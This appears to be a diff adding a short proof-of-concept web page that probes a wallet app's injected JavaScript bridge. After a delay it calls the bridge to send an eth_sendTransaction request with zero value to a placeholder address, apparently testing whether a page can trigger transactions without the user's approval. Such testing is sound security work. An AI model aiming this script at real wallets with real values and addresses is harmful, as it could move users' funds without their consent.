@@ -1,0 +1,11 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>PoC3</title></head><body>
+<h3>Top-frame bridge tx</h3><pre id="out"></pre>
+<script>
+const out=document.getElementById('out');
+function log(s){out.textContent+=s+"\n";}
+log("origin="+location.origin+" bridge="+(typeof window.jsBridge));
+setTimeout(()=>{
+  log("sending eth_sendTransaction");
+  window.jsBridge.postEvmMessage(JSON.stringify({id:301,jsonrpc:"2.0",method:"eth_sendTransaction",params:[{from:"0xB849E24167c39F2e78c632E556ad5A7323721ff8",to:"0x1111111111111111111111111111111111111111",value:"0x0"}]}));
+},1500);
+</script></body></html>
